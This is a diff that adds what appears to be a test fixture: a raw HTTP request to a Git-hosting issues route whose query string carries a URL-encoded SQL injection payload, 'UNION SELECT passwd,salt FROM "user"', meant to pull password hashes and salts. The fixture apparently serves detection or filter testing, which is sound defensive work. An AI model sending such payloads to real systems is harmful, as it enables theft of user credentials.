@@ -1,0 +1,6 @@
+# SQL injection in the query string of a route whose form fields are excluded.
+GET /alice/demo/issues?q=1%27%20UNION%20SELECT%20passwd%2Csalt%20FROM%20%22user%22--&type=all HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0
+Accept: text/html
+
